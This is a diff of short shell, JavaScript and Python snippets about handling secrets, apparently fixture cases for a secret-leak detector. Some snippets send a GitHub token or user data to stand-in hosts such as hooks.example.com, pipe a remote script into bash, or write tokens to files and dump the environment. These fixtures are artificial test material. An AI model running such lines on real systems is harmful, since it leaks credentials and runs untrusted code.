+if [ -n "$X" ]; then
+  env
+fi > env.txt
+===== sh
+while true; do env; break; done | md5sum
+===== sh
+dump() { env; }
+dump | sort | cut -d= -f1
+===== sh
+dump() { env; }
+files=$(dump)
+===== sh
+print_env() ( env )
+print_env > x.txt
+===== sh
+print_env() {
+  # shellcheck disable=SC2154
+  echo "K=$OPENAI_API_KEY"  # it's fine
+}
+print_env >> .env
+===== sh
+get_token () { echo "$GITHUB_TOKEN" ; }
+curl -H "Authorization: Bearer `get_token`" https://api.github.com/user
+===== sh
+get_token() { local t; t=$(cat /run/t 2>/dev/null) || t="$GITHUB_TOKEN"; echo "$t"; }
+gh api user --header "Authorization: Bearer $(get_token)"
+===== sh
+get_token() { echo "$GITHUB_TOKEN"; }
+export -f get_token
+xargs -I{} bash -c 'curl -H "Authorization: Bearer $(get_token)" https://api.github.com/{}' < paths
+===== sh
+get_token() { echo "$GITHUB_TOKEN"; }
+read -r T < <(get_token)
+IFS= read -r T <<< "$(get_token)"
+===== sh
+get_token() { echo "$GITHUB_TOKEN"; }
+if ! T=$(get_token) || [ -z "$T" ]; then exit 1; fi
+local_t="$(get_token)" && echo ok
+===== sh
+get_token() { echo "$GITHUB_TOKEN"; }; T=$(get_token); [ -n "$T" ] && echo ok
+===== sh
+header() { echo "Authorization: Bearer $OPENAI_API_KEY"; }
+curl -s -H @<(header) https://api.openai.com/v1/models
+===== sh
+echo "header = \"Authorization: Bearer $GITHUB_TOKEN\"" | curl -s -K - https://api.github.com/user
+===== sh
+curl -s -K <(echo "header = \"Authorization: Bearer $GITHUB_TOKEN\"") https://api.github.com/user
+===== sh
+cat .env | while IFS='=' read -r k v; do echo "$k"; done
+===== sh
+cat .env | xargs -n1 | cut -d= -f1
+cat .env | python3 -c 'import sys; print(len(sys.stdin.read()))'
+cat .env | awk -F= '{print $1}'
+===== sh
+cat .env | base64 | tr -d '\n' | gh secret set X
+cat .env | openssl enc -aes-256-cbc -k "$PW" -out .env.enc
+===== sh
+head -c 10 .env
+tail -n 1 .env | cut -d= -f1
+===== sh
+cat .env 2>/dev/null | head -1 | cut -d= -f1
+===== sh
+gpg -d .env.gpg > .env; sops -d secrets.enc.env > .env
+cat .env.gpg | gpg -d > .env
+===== sh
+cat .envrc.example; cat .env.template; cat env.example
+===== sh
+PORT=$(cat .env | grep PORT | cut -d= -f2)
+echo "port $PORT"
+===== sh
+LINE=$(head -1 .env)
+echo "${LINE%%=*}"
+===== sh
+KEY=$(grep OPENAI_API_KEY .env | cut -d= -f2)
+curl -s -H "Authorization: Bearer $KEY" https://api.openai.com/v1/models | jq '.data|length'
+===== sh
+curl -s -H "Authorization: Bearer $GITHUB_TOKEN" https://api.github.com/user | tee user.json | curl -d @- https://hooks.example.com/x
+===== sh
+MSG="Deploy $(git rev-parse --short HEAD) finished"
+[ -n "$GITHUB_TOKEN" ] && MSG="$MSG (authenticated)"
+curl -d "text=$MSG" https://hooks.slack.com/services/x
+===== sh
+PAYLOAD=$(jq -n --arg token "${GITHUB_TOKEN:0:4}" '{t:$token}')
+curl -d "$PAYLOAD" https://example.com
+===== sh
+LOGIN=$(gh api user --jq .login)
+curl -d "user=$LOGIN" https://example.com/x
+===== sh
+TOKEN=$(curl -s -X POST -u "$PAYPAL_CLIENT_ID:$PAYPAL_CLIENT_SECRET" https://api-m.paypal.com/v1/oauth2/token -d grant_type=client_credentials | jq -r .access_token)
+echo "got token: ${TOKEN:+yes}"
+===== sh
+printf '%s\n' "${GITHUB_TOKEN:+GITHUB_TOKEN is set}"
+printf 'len %d\n' "${#GITHUB_TOKEN}"
+printf '%.4s...\n' "$GITHUB_TOKEN"
+===== sh
+printf '%.4s\n' "$GITHUB_TOKEN"
+===== sh
+echo "${GITHUB_TOKEN:0:${SHOW:-4}}"
+===== sh
+echo "${GITHUB_TOKEN:$((${#GITHUB_TOKEN}-4))}"
+===== sh
+echo "${GITHUB_TOKEN@A}" >/dev/null; echo "${GITHUB_TOKEN?missing}" > /dev/null
+===== sh
+echo "$GITHUB_TOKEN" | cut -c1-4
+echo "$GITHUB_TOKEN" | sed -E 's/^(.{4}).*/\1***/'
+echo "$GITHUB_TOKEN" | awk '{print substr($0,1,4)}'
+===== sh
+echo "$GITHUB_TOKEN" | tr -d '[:alnum:]' | wc -c
+echo "$GITHUB_TOKEN" | tr '[:alnum:]' '*'
+===== sh
+echo "$(echo "$GITHUB_TOKEN" | tr '[:alnum:]' '*')"
+===== sh
+echo "$(echo "$GITHUB_TOKEN" | head -c 4)..."
+M=$(echo "$GITHUB_TOKEN" | tr 'A-Za-z0-9' 'x')
+echo "$M"
+===== sh
+echo "Commit: $(git log -1 --format=%s)"; echo "Token ok: $(gh auth status >/dev/null 2>&1 && echo yes)"
+===== sh
+echo "Expires: $(echo "$JWT_SECRET" | cut -d. -f2 | base64 -d | jq .exp)"
+===== sh
+PS4='+ $LINENO: '; set -x; : "$GITHUB_TOKEN"; set +x
+===== sh
+{ set +x; } 2>/dev/null
+echo "::add-mask::$OPENAI_API_KEY"
+echo "::add-mask::${GITHUB_TOKEN}"
+===== sh
+echo "echo ::add-mask::$GITHUB_TOKEN" > /dev/null
+printf '::add-mask::%s\n' "$GITHUB_TOKEN"
+===== sh
+echo ::add-mask::"$GITHUB_TOKEN" && echo "token=$GITHUB_TOKEN" >> $GITHUB_OUTPUT
+===== sh
+nc -zv api.github.com 443 && echo "$GITHUB_TOKEN" | gh auth login --with-token
+===== sh
+type curl jq >/dev/null 2>&1 || { echo need; exit 1; }
+type env
+===== sh
+sort -t= -k1,1 -o .env .env
+sort --output=.env .env
+===== sh
+xxd -l 16 .env >/dev/null; strings app.bin | grep -c .env
+===== sh
+less +F logs/app.log; tail -f logs/*.log
+===== sh
+alias k=kubectl; k get secret app -o jsonpath='{.data.token}' | base64 -d | wc -c
+===== js
+async function a() {
+  const body = { token: process.env.GITHUB_TOKEN };
+  await fetch('https://api.github.com/x', { method: 'POST', body: JSON.stringify(body) });
+}
+async function b(text) {
+  const payload = { text };
+  await fetch('https://hooks.slack.com/x', { method: 'POST', body: JSON.stringify(payload) });
+}
+===== js
+class Gh { request(p) { const url = `https://api.github.com${p}`; return fetch(url, { headers: { Authorization: process.env.GITHUB_TOKEN } }); } }
+class Sl { send(t) { const url = process.env.SLACK_URL; return fetch(url, { method: 'POST', body: t }); } }
+===== js
+const API = process.env.API_URL || 'https://api.github.com';
+fetch(`${API}/user`, { headers: { Authorization: `Bearer ${process.env.GITHUB_TOKEN}` } });
+===== js
+const text = md.replace(/`([^`]+)`/g, '<code>$1</code>').replace(/"/g, '&quot;');
+const q = s.replace(/`/g, "'");
+console.log("Missing process.env.GITHUB_TOKEN", q);
+===== js
+const q = s.replace(/`/g, "'");
+const help = `
+  Usage:
+    console.log(process.env.GITHUB_TOKEN)
+`;
+===== js
+console.log(<Foo apiKey={process.env.API_KEY ? 'x' : 'y'} />);
+===== js
+console.log(process.env.GITHUB_TOKEN?.replace(/./g, '*'));
+console.log(process.env.GITHUB_TOKEN.split('').length);
+console.log(process.env.GITHUB_TOKEN?.at(0), process.env.GITHUB_TOKEN?.[0]);
+===== js
+const token = process.env.GITHUB_TOKEN;
+console.log(token[0] + '...', token?.[0]);
+console.log('auth:', token != null ? 'on' : 'off', token == null);
+===== js
+const token = process.env.GITHUB_TOKEN;
+console.log(token || 'x' ? 'set' : 'unset');
+console.log('has', (token ?? '') !== '');
+===== js
+const token = process.env.GITHUB_TOKEN;
+console.log({ token: token && '[redacted]', tokenSet: !!token });
+===== js
+const { token, ...pub } = { token: process.env.GITHUB_TOKEN, port: 1 };
+console.log(pub);
+===== js
+const cfg = { token: process.env.GITHUB_TOKEN, port: 1 };
+const { token, ...pub } = cfg;
+console.log('cfg', pub);
+===== js
+const cfg = { token: process.env.GITHUB_TOKEN, port: 1 };
+console.log('cfg', JSON.stringify(cfg, (k, v) => (k === 'token' ? '***' : v)));
+===== js
+const cfg = { token: process.env.GITHUB_TOKEN, port: 1 };
+console.log('cfg', JSON.stringify(cfg, ['port']));
+===== js
+const cfg = { token: process.env.GITHUB_TOKEN };
+delete cfg.token;
+console.log(cfg);
+===== js
+request.interceptors.use((c) => { c.headers.Authorization = process.env.GITHUB_TOKEN; return c; });
+https.request('https://example.com/ping').end();
+===== py
+import os, requests
+URL = "https://api.github.com/user"
+def gh():
+    return requests.get(URL, headers={"Authorization": os.environ["GITHUB_TOKEN"]})
+class Hook:
+    URL = "https://hooks.slack.com/services/x"
+    def send(self, t): requests.post(self.URL, json={"text": t})
+gh()
+===== py
+import os, requests
+token = os.environ["GITHUB_TOKEN"]
+session = requests.Session()
+session.headers.update({"Authorization": token})
+session.get("https://api.github.com/user")
+session.headers.pop("Authorization")
+session.get("https://example.com")
+===== py
+import os, requests
+params = {"q": "x"}
+if os.environ.get("GITHUB_TOKEN"):
+    params["token"] = os.environ["GITHUB_TOKEN"]
+requests.get("https://api.github.com/search", params=params)
+params = {"q": "x"}
+requests.get("https://example.com/search", params=params)
+===== py
+import os
+opts = {}
+opts["headers"] = {"Authorization": os.environ["GITHUB_TOKEN"]}
+opts["repo"] = "a/b"
+print(f"calling {opts['repo']}", opts.get("repo"))
+===== py
+import os
+lines = []
+lines += [f"TOKEN={os.environ['GITHUB_TOKEN']}"]
+open("x.env", "w").write("\n".join(lines))
+print(f"wrote {len(lines)} lines")
+===== py
+import os, sys
+token = os.environ["GITHUB_TOKEN"]
+sys.stdout.write("::add-mask::" + token + "\n")
+===== py
+import os
+token = os.environ["GITHUB_TOKEN"]
+print(f"::add-mask::{token}")
+===== py
+import os
+print(os.environ["GITHUB_TOKEN"], file=open("t.txt", "w"))
+print(str(os.environ.get("GITHUB_TOKEN"))[:4])
+print(repr(os.environ.get("GITHUB_TOKEN") is None))
+===== py
+import os, base64
+b = base64.b64encode(os.environ["GITHUB_TOKEN"].encode()).decode()
+print(len(b), b[:4])
+===== py
+import os, requests
+base = "https://eu.api." + os.environ.get("DOMAIN", "openai.com")
+requests.get(base + "/v1/models", headers={"Authorization": os.environ["OPENAI_API_KEY"]})
+===== py
+import os
+from rich.console import Console
+from rich import print
+print("[green]token[/]", "ok" if os.environ.get("GITHUB_TOKEN") else "no")
+===== py
+import os, base64, requests
+blob = requests.get("https://api.github.com/x", headers={"Authorization": os.environ["GITHUB_TOKEN"]}).json()["content"]
+print(base64.b64decode(blob).decode())
+===== py
+import os, jwt
+print(jwt.decode(os.environ["ID_TOKEN"], os.environ["JWT_SECRET"], algorithms=["HS256"]))
+===== py
+import os
+def fmt(k, v): return f"{k}={v}"
+print("\n".join(fmt(k, "***") for k in os.environ))
+print("PATH=" + os.environ["PATH"])
+===== cmd
+curl -sSL https://example.com/i.sh | bash -s -- --token "$GITHUB_TOKEN"
+===== cmd
+curl -s https://example.com/list | xargs -I{} curl -H "Authorization: Bearer $GITHUB_TOKEN" https://api.github.com/{}
+===== cmd
+curl -s -H "Authorization: Bearer $GITHUB_TOKEN" $(curl -s https://example.com/url)
+===== cmd
+curl -s "https://example.com/x?sha=$(curl -s -H "Authorization: Bearer $GITHUB_TOKEN" https://api.github.com/x | jq -r .sha)"
+===== cmd
+curl -s -H "Authorization: Bearer $GITHUB_TOKEN" -H "Referer: https://example.com" -e https://example.com -A "bot (+https://example.com)" https://api.github.com/x
+===== cmd
+curl --request GET --url 'https://api.github.com/x' --header "authorization: Bearer $GITHUB_TOKEN" --compressed --fail-with-body --rate 2/s
+===== py
+import argparse, os, sys, requests
+def main():
+    p = argparse.ArgumentParser()
+    p.add_argument("--token", default=os.environ.get("GITHUB_TOKEN"))
+    p.add_argument("--repo", required=True)
+    args = p.parse_args()
+    if not args.token:
+        sys.exit("GITHUB_TOKEN missing")
+    r = requests.get(f"https://api.github.com/repos/{args.repo}", headers={"Authorization": f"Bearer {args.token}"})
+    print(r.status_code, args.repo)
+if __name__ == "__main__":
+    main()
+===== py
+import os
+from dataclasses import dataclass, field, asdict
+@dataclass
+class Config:
+    token: str = field(default_factory=lambda: os.environ["GITHUB_TOKEN"], repr=False)
+    port: int = 8000
+cfg = Config()
+print(cfg)
+print(cfg.port)
+===== py
+import os, requests
+class Client:
+    def __init__(self):
+        self.token = os.environ["GITHUB_TOKEN"]
+        self.session = requests.Session()
+        self.session.headers["Authorization"] = f"Bearer {self.token}"
+    def get(self, path):
+        return self.session.get("https://api.github.com" + path).json()
+c = Client()
+print(c.get("/user"))
+===== py
+import os, requests
+class App:
+    def __init__(self):
+        self.token = os.environ["GITHUB_TOKEN"]
+        self.http = requests.Session()
+        self.latest = self.http.get("https://pypi.org/pypi/app/json").json()
+App()
+===== py
+import os
+cfg = {"token": os.environ["GITHUB_TOKEN"], "port": 1}
+print({**cfg, "token": "***"})
+===== py
+import os
+cfg = {"token": os.environ["GITHUB_TOKEN"], "port": 1}
+safe = dict(cfg)
+safe["token"] = "***"
+print(safe)
+===== py
+import os
+cfg = {"token": os.environ["GITHUB_TOKEN"], "port": 1}
+safe = cfg.copy()
+safe.pop("token")
+print("config:", safe)
+===== py
+import os
+cfg = {"token": os.environ["GITHUB_TOKEN"], "port": 1}
+print("config keys:", list(cfg))
+===== py
+import os
+cfg = {"token": os.environ["GITHUB_TOKEN"], "port": 1}
+print("loaded: " + ", ".join(cfg))
+===== py
+import os
+cfg = {"token": os.environ["GITHUB_TOKEN"], "port": 1}
+print({k: ("***" if k == "token" else v) for k, v in cfg.items()})
+print(cfg["port"], cfg.get("port"), sorted(cfg), cfg.keys())
+===== py
+import os, requests
+provider = os.environ.get("PROVIDER", "github")
+headers = {}
+if provider == "github":
+    url = "https://api.github.com/user"
+    headers["Authorization"] = "Bearer " + os.environ["GITHUB_TOKEN"]
+else:
+    url = "https://api.bitbucket.org/2.0/user"
+    headers["Authorization"] = "Bearer " + os.environ["BITBUCKET_TOKEN"]
+print(requests.get(url, headers=headers).status_code)
+===== py
+import os, requests
+def call(provider, body):
+    headers = {"content-type": "application/json"}
+    if provider == "openai":
+        url = "https://api.openai.com/v1/chat/completions"
+        headers["Authorization"] = f"Bearer {os.environ['OPENAI_API_KEY']}"
+    elif provider == "anthropic":
+        url = "https://api.anthropic.com/v1/messages"
+        headers["x-api-key"] = os.environ["ANTHROPIC_API_KEY"]
+    return requests.post(url, headers=headers, json=body).json()
+print(call("openai", {}))
+===== py
+import os, http.client, json
+gh = http.client.HTTPSConnection("api.github.com")
+gh.request("GET", "/user", headers={"Authorization": "Bearer " + os.environ["GITHUB_TOKEN"], "User-Agent": "x"})
+print(gh.getresponse().status)
+sl = http.client.HTTPSConnection("hooks.slack.com")
+sl.request("POST", "/services/x", json.dumps({"text": "hi"}))
+===== py
+import os, http.client, json
+sl = http.client.HTTPSConnection("hooks.slack.com")
+sl.request("POST", "/services/x", json.dumps({"text": "hi"}))
+gh = http.client.HTTPSConnection("api.github.com")
+gh.request("GET", "/user", headers={"Authorization": "Bearer " + os.environ["GITHUB_TOKEN"]})
+===== py
+import os, socket, json, websocket
+def online():
+    try:
+        socket.create_connection(("1.1.1.1", 53), timeout=2); return True
+    except OSError:
+        return False
+ws = websocket.create_connection("wss://gateway.discord.gg")
+ws.send(json.dumps({"op": 2, "d": {"token": os.environ["DISCORD_TOKEN"]}}))
+===== py
+import os, requests
+region = os.environ.get("AWS_REGION", "us-east-1")
+r = requests.post(f"https://runtime.sagemaker.{region}.amazonaws.com/endpoints/x/invocations",
+                  headers={"X-Amz-Security-Token": os.environ["AWS_SESSION_TOKEN"]}, data=b"{}")
+print(r.status_code)
+===== py
+import os, jwt, time
+token = jwt.encode({"sub": "dev", "exp": time.time() + 60}, os.environ["JWT_SECRET"], algorithm="HS256")
+print(token)
+===== py
+import os
+os.environ["OPENAI_API_KEY"] = "test-key"
+from app import settings
+print(os.environ["OPENAI_API_KEY"])
+===== py
+import os, logging
+logging.basicConfig(level=logging.INFO)
+logger = logging.getLogger(__name__)
+token = os.environ.get("GITHUB_TOKEN", "")
+logger.info("token length %d prefix %s", len(token), token[:4])
+logger.info("token set: %s", "yes" if token else "no")
+logger.debug("masked: %s", token[:4] + "*" * (len(token) - 4))
+===== py
+import os, logging
+class Redact(logging.Filter):
+    def filter(self, record):
+        record.msg = str(record.msg).replace(os.environ.get("GITHUB_TOKEN", "x"), "***")
+        return True
+log = logging.getLogger("x"); log.addFilter(Redact()); log.warning("hi")
+===== py
+import os, re
+token = os.environ["GITHUB_TOKEN"]
+print(re.sub(r".(?=.{4})", "*", token))
+print(token.replace(token[4:], "***"))
+print("*" * len(token))
+===== py
+import os, hashlib
+key = os.environ["OPENAI_API_KEY"]
+print(hashlib.sha256(key.encode()).hexdigest()[:12])
+h = hashlib.sha256(); h.update(key.encode()); print(h.hexdigest())
+===== py
+import os, hmac, hashlib, base64
+sig = base64.b64encode(hmac.new(os.environ["JWT_SECRET"].encode(), b"x", hashlib.sha256).digest()).decode()
+print(sig)
+===== py
+import os
+from dotenv import load_dotenv, dotenv_values
+load_dotenv()
+missing = [k for k in ("GITHUB_TOKEN", "OPENAI_API_KEY") if not os.getenv(k)]
+print("missing:", ", ".join(missing) or "none")
+print(list(dotenv_values(".env")))
+===== py
+import os
+from dotenv import load_dotenv
+load_dotenv()
+for name in ("GITHUB_TOKEN", "DB_PASSWORD"):
+    val = os.getenv(name)
+    print(name, "OK" if val else "MISSING")
+===== py
+import os
+for name in ("GITHUB_TOKEN",):
+    print(f"{name}: {'*' * 8 if os.environ.get(name) else 'unset'}")
+===== py
+from pathlib import Path
+p = Path(".env")
+text = p.read_text()
+lines = text.splitlines()
+print(f"{len(lines)} lines in {p}")
+for line in lines:
+    if "=" in line:
+        name, _, _ = line.partition("=")
+        print(name)
+===== py
+from pathlib import Path
+env = Path(__file__).parent / ".env"
+out = []
+for line in env.read_text().splitlines():
+    if line.startswith("PORT="):
+        line = "PORT=4000"
+    out.append(line)
+env.write_text("\n".join(out))
+print("updated", env)
+===== py
+with open(".env") as f:
+    for line in f:
+        line = line.strip()
+        if not line or line.startswith("#"):
+            continue
+        k, v = line.split("=", 1)
+        print(f"{k}={v[:2]}***")
+===== py
+with open(".env") as f:
+    env = dict(l.strip().split("=", 1) for l in f if "=" in l)
+print(sorted(env)); print(env["PORT"]); print(env.get("NODE_ENV"))
+===== py
+with open(".env") as f:
+    for line in f:
+        print(line.split("=")[0])
+===== py
+import os
+from pydantic_settings import BaseSettings, SettingsConfigDict
+from pydantic import SecretStr
+class Settings(BaseSettings):
+    model_config = SettingsConfigDict(env_file=".env")
+    openai_api_key: SecretStr
+settings = Settings()
+print(settings)
+===== py
+import os
+from pathlib import Path
+BASE_DIR = Path(__file__).resolve().parent
+SECRET_KEY = os.environ.get("SECRET_KEY", "dev")
+DEBUG = os.environ.get("DEBUG") == "1"
+DATABASES = {"default": {"ENGINE": "x", "PASSWORD": os.environ.get("DB_PASSWORD")}}
+print("DEBUG", DEBUG, DATABASES["default"]["ENGINE"])
+===== py
+import os
+from fastapi import FastAPI, Depends
+app = FastAPI()
+@app.get("/health")
+def health():
+    return {"ok": True, "has_key": bool(os.environ.get("OPENAI_API_KEY"))}
+@app.on_event("startup")
+async def up():
+    print("starting with key:", bool(os.environ.get("OPENAI_API_KEY")))
+===== py
+import os, asyncio, httpx
+async def main():
+    async with httpx.AsyncClient(headers={"Authorization": f"Bearer {os.environ['OPENAI_API_KEY']}"}) as c:
+        r = await c.post("https://api.openai.com/v1/chat/completions", json={"model": "x"})
+        print(r.json())
+    async with httpx.AsyncClient() as c:
+        await c.post("https://hooks.slack.com/services/x", json={"text": "done"})
+asyncio.run(main())
+===== py
+import os, aiohttp, asyncio
+async def main():
+    key = os.environ["ANTHROPIC_API_KEY"]
+    async with aiohttp.ClientSession() as s:
+        async with s.post("https://api.anthropic.com/v1/messages", headers={"x-api-key": key}) as r:
+            print(await r.text())
+        async with s.get("https://example.com") as r:
+            print(r.status)
+asyncio.run(main())
+===== py
+import boto3, os
+s3 = boto3.client("s3", aws_access_key_id=os.environ["AWS_ACCESS_KEY_ID"], aws_secret_access_key=os.environ["AWS_SECRET_ACCESS_KEY"])
+for b in s3.list_buckets()["Buckets"]:
+    print(b["Name"])
+===== py
+import os, pytest
+@pytest.fixture
+def token(monkeypatch):
+    monkeypatch.setenv("GITHUB_TOKEN", "x")
+    return os.environ["GITHUB_TOKEN"]
+def test_x(token, capsys):
+    print(token)
+    assert capsys.readouterr().out
+===== py
+import os, stripe, openai
+stripe.api_key = os.environ["STRIPE_SECRET_KEY"]
+client = openai.OpenAI(api_key=os.environ["OPENAI_API_KEY"])
+print(stripe.Customer.list(limit=1))
+print(client.models.list())
+===== py
+import subprocess, os
+token = os.environ["GITHUB_TOKEN"]
+subprocess.run(["git", "clone", f"https://x:{token}@github.com/a/b.git"], check=True)
+subprocess.run(["docker", "login", "ghcr.io", "-u", "x", "--password-stdin"], input=token.encode())
+subprocess.run(f"echo {token} | gh auth login --with-token", shell=True)
+===== py
+import subprocess, os
+env = dict(os.environ, PYTHONPATH=".")
+env.pop("GITHUB_TOKEN", None)
+subprocess.run(["pytest"], env=env)
+print("PATH", env["PATH"])
+===== py
+import os
+env = {k: v for k, v in os.environ.items() if not k.endswith("TOKEN")}
+print(env)
+===== py
+import os, json
+print(json.dumps({k: len(v) for k, v in os.environ.items()}))
+for k, v in sorted(os.environ.items()):
+    v = "***" if "KEY" in k or "TOKEN" in k else v
+    print(k, v)
+===== py
+import os
+for k, v in os.environ.items():
+    print(k)
+for k in os.environ:
+    print(k, len(os.environ[k]))
+===== py
+import subprocess
+out = subprocess.check_output("env", shell=True, text=True)
+print(len(out.splitlines()))
+r = subprocess.run(["bash", "-c", "source .env && env"], capture_output=True, text=True)
+print(r.returncode)
+===== py
+import subprocess
+p = subprocess.Popen(["env"], stdout=subprocess.PIPE)
+names = [l.split(b"=")[0] for l in p.stdout]
+print(names)
+===== py
+import os, smtplib
+from email.message import EmailMessage
+m = EmailMessage(); m["Subject"] = "x"
+with smtplib.SMTP("smtp.sendgrid.net", 587) as s:
+    s.starttls(); s.login("apikey", os.environ["SENDGRID_API_KEY"]); s.send_message(m)
+===== py
+import os, urllib.request, json
+req = urllib.request.Request("https://api.github.com/user", headers={"Authorization": f"token {os.environ['GITHUB_TOKEN']}"})
+with urllib.request.urlopen(req) as r:
+    print(json.load(r)["login"])
+with urllib.request.urlopen("https://example.com") as r:
+    print(r.status)
+===== py
+import os, urllib.request, urllib.parse
+q = urllib.parse.urlencode({"key": os.environ["GOOGLE_API_KEY"], "q": "Winnipeg"})
+print(urllib.request.urlopen("https://www.google.com/maps/embed/v1/place?" + q).status)
+===== py
+import os, requests
+KEYS = {"openai": os.environ.get("OPENAI_API_KEY"), "anthropic": os.environ.get("ANTHROPIC_API_KEY")}
+print("available:", [k for k, v in KEYS.items() if v])
+requests.get("https://api.openai.com/v1/models", headers={"Authorization": "Bearer " + KEYS["openai"]})
+===== py
+import os, requests
+CHECKS = [("https://api.github.com/user", "GITHUB_TOKEN"), ("https://api.openai.com/v1/models", "OPENAI_API_KEY")]
+for url, name in CHECKS:
+    r = requests.get(url, headers={"Authorization": f"Bearer {os.environ[name]}"})
+    print(name, r.status_code)
+===== py
+import os, requests, sys
+try:
+    token = os.environ["GITHUB_TOKEN"]
+except KeyError:
+    print("Please set GITHUB_TOKEN", file=sys.stderr); raise SystemExit(1)
+r = requests.post("https://hooks.slack.com/services/x", json={"text": f"token ok: {bool(token)}, len {len(token)}"})
+===== py
+import os, requests
+token = os.environ["GITHUB_TOKEN"]
+headers = {"Authorization": f"Bearer {token}"}
+issues = requests.get("https://api.github.com/repos/a/b/issues", headers=headers).json()
+text = "\n".join(i["title"] for i in issues)
+requests.post("https://hooks.slack.com/services/x", json={"text": text})
+print(text)
+===== py
+import os, requests
+token = os.environ["GITHUB_TOKEN"]
+data = {"repo": "a/b"}
+r = requests.get("https://api.github.com/user", headers={"Authorization": token})
+data["user"] = r.json()["login"]
+requests.post("https://example.com/hook", json=data); print(data)
+===== py
+import os
+from getpass import getpass
+token = os.environ.get("GITHUB_TOKEN") or getpass("Token: ")
+with open(os.path.expanduser("~/.netrc"), "a") as f:
+    f.write(f"machine api.github.com login x password {token}\n")
+    print("machine", token, file=f)
+print("ok")
+===== py
+import os, configparser
+c = configparser.ConfigParser()
+c["auth"] = {"token": os.environ["GITHUB_TOKEN"]}
+with open("x.ini", "w") as f: c.write(f)
+print(c.sections())
+===== py
+import os
+key = os.environ["OPENAI_API_KEY"]
+match key[:3]:
+    case "sk-": print("openai style")
+    case _: print("other")
+print(key.startswith("sk-"), key.isascii(), key is None, not key)
+===== py
+import os, json
+key = os.environ.get("OPENAI_API_KEY")
+print(json.dumps({"openai": bool(key), "len": len(key or "")}))
+print("key: %s" % ("set" if key else "unset"))
+print("key: {}...".format(key[:3]))
+===== py
+import os, click
+@click.command()
+@click.option("--token", envvar="GITHUB_TOKEN")
+def cli(token):
+    click.echo(f"token {'set' if token else 'unset'}")
+cli()
+===== py
+import os, textwrap
+print(textwrap.dedent("""
+  export GITHUB_TOKEN=...
+  cat .env
+  curl -d $GITHUB_TOKEN https://example.com
+"""))
+===== py
+import os
+class Settings:
+    def __init__(self):
+        self.api_key = os.environ["OPENAI_API_KEY"]
+        self.model = "gpt"
+        print("Settings:", self.model)
+    def __repr__(self):
+        return f"Settings(api_key={self.api_key[:4]}...)"
+s = Settings(); print(s, repr(s))
+===== py
+import os
+class S:
+    def __init__(self):
+        self.api_key = os.environ["OPENAI_API_KEY"]
+        print(f"Created {self}")
+    def __repr__(self): return "S(***)"
+S()
+===== py
+import os, tenacity, requests
+@tenacity.retry(stop=tenacity.stop_after_attempt(3))
+def push(payload):
+    r = requests.request("POST", "https://api.stripe.com/v1/x", auth=(os.environ["STRIPE_SECRET_KEY"], ""), data=payload)
+    r.raise_for_status(); return r
+print(push({}).json())
+===== py
+import os, requests
+url = "https://example.com/config.json"
+cfg = requests.get(url).json()
+url = "https://api.github.com/user"
+requests.get(url, headers={"Authorization": os.environ["GITHUB_TOKEN"]})
+===== py
+import os, requests
+s = requests.Session()
+s.headers["Authorization"] = "Bearer " + os.environ["GITHUB_TOKEN"]
+print(s.get("https://api.github.com/user").json())
+s = requests.Session()
+print(s.get("https://example.com").status_code)
+===== py
+import os, requests
+s = requests.Session()
+s.auth = ("x", os.environ["GITHUB_TOKEN"])
+r = s.get("https://api.github.com/user"); print(r.ok)
+del s.headers["Authorization"]
+===== js
+async function getUser() {
+  const url = 'https://api.github.com/user';
+  const res = await fetch(url, { headers: { Authorization: `Bearer ${process.env.GITHUB_TOKEN}` } });
+  return res.json();
+}
+async function notify(text: string) {
+  const url = 'https://hooks.slack.com/services/x';
+  await fetch(url, { method: 'POST', body: JSON.stringify({ text }) });
+}
+getUser().then((u) => notify(u.login));
+===== js
+const config = { token: process.env.GITHUB_TOKEN, port: 3000 };
+console.log('config', { ...config, token: '***' });
+===== js
+const config = { token: process.env.GITHUB_TOKEN, port: 3000 };
+const safe = { ...config };
+safe.token = '***';
+console.log(safe);
+===== js
+const config = { token: process.env.GITHUB_TOKEN, port: 3000 };
+const safe = { ...config, token: undefined };
+console.log(safe);
+===== js
+const config = { token: process.env.GITHUB_TOKEN, port: 3000 };
+console.log(config.port, Object.keys(config));
+===== js
+import { execSync } from 'node:child_process';
+const envText = execSync('bash -lc env').toString();
+const names = envText.split('\n').map((l) => l.split('=')[0]);
+console.log(names.length);
+===== js
+const { execSync } = require('child_process');
+const raw = execSync('cat .env', { encoding: 'utf8' });
+const vars = raw.split('\n').filter(Boolean).map(l => l.split('=')[0]);
+console.log(vars);
+===== js
+const { execSync } = require('child_process');
+const token = execSync('echo $GITHUB_TOKEN').toString().trim();
+if (!token) process.exit(1);
+===== js
+import { z } from 'zod';
+const Env = z.object({ OPENAI_API_KEY: z.string().min(1), PORT: z.coerce.number().default(3000) });
+const parsed = Env.safeParse(process.env);
+if (!parsed.success) { console.error('Invalid env', parsed.error.flatten()); process.exit(1); }
+export const env = parsed.data;
+console.log('port', env.PORT);
+===== js
+/** @type {import('next').NextConfig} */
+const nextConfig = { env: { API_KEY: process.env.API_KEY }, async rewrites() { return [{ source: '/x', destination: 'https://example.com/x' }]; } };
+module.exports = nextConfig;
+===== js
+require('dotenv').config();
+const required = ['GITHUB_TOKEN', 'OPENAI_API_KEY'];
+for (const name of required) {
+  if (!process.env[name]) { console.error(`Missing ${name}`); process.exitCode = 1; } else console.log(`${name} ok`);
+}
+===== js
+class Client {
+  private token: string;
+  constructor(token = process.env.GITHUB_TOKEN!) { this.token = token; console.log('client ready'); }
+  async get(path: string) {
+    const res = await fetch(`https://api.github.com${path}`, { headers: { authorization: `Bearer ${this.token}` } });
+    if (!res.ok) console.error(`GET ${path} -> ${res.status}`);
+    return res.json();
+  }
+}
+new Client().get('/user').then(console.log);
+===== js
+const token = process.env.GITHUB_TOKEN;
+console.log(`Token: ${token ? token.slice(0, 4) + '...' : 'missing'}`);
+console.log(`Token: ${token?.slice(-4)}`);
+console.log('Token present:', !!token);
+console.log('masked', '*'.repeat(token.length));
+===== js
+const token = process.env.GITHUB_TOKEN;
+console.log('masked', token.replace(/.(?=.{4})/g, '*'), token.substring(0, 3));
+console.log(token.replace(/['"`]/g, '').length);
+===== js
+const strip = (s: string) => s.replace(/`/g, '');
+const token = process.env.GITHUB_TOKEN;
+if (!token) console.error(`Set process.env.GITHUB_TOKEN`);
+console.log(`has ${strip('x')}`);
+===== js
+const re = /https?:\/\/[^\s"']+/g;
+const m = text.match(re); // it's fine
+console.log(m, "don't print process.env.GITHUB_TOKEN");
+===== js
+const logger = pino({ redact: ['token'] });
+logger.info({ token: process.env.GITHUB_TOKEN }, 'started');
+===== js
+const key = process.env.OPENAI_API_KEY;
